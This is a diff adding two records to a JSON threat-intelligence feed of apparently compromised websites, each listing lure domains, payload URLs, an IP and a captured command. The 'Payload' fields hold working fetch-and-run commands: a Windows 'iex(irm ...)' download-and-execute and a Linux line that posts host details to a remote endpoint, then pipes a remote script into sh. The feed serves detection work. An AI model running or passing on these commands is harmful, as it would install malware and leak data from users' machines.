@@ -990,5 +990,56 @@
     ],
     "ReportId": "cmxdwnazz02d10omltmpula0k",
     "ScannedAt": "2026-12-07T23:32:02.348000+00:00"
+  },
+  {
+    "UrlDomain": "bahcelievlertasimaciliik.cyou",
+    "DeliveryUrl": [
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "104.21.92.179"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmxdxlvi202md0omlaap29j8q",
+    "ScannedAt": "2026-12-07T23:58:55.238000+00:00"
+  },
+  {
+    "UrlDomain": "ebrosolar.es",
+    "DeliveryUrl": [
+      "browse-gh-codes.beer",
+      "script.google.com",
+      "script-six-tawny.vercel.app"
+    ],
+    "PayloadUrl": [
+      "https://script-six-tawny.vercel.app/lin",
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/win",
+      "https://script-six-tawny.vercel.app/mac"
+    ],
+    "IP": [
+      "217.160.0.127"
+    ],
+    "Related": [],
+    "Payload": "curl -sL -d \"id=c3336108-8bea-47d8-9cb1-93d3becd5b7e&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Febrosolar[.]es%2F&os=Linux%20x86_64&lastVisitAt=2026-12-07T23%3A58%3A32.431Z&lastShellAt=2026-12-07T23%3A58%3A32.431Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/lin"
+    ],
+    "ReportId": "cmxdxlou802l10omlyncb49ji",
+    "ScannedAt": "2026-12-07T23:58:46.539000+00:00"
   }
 ]
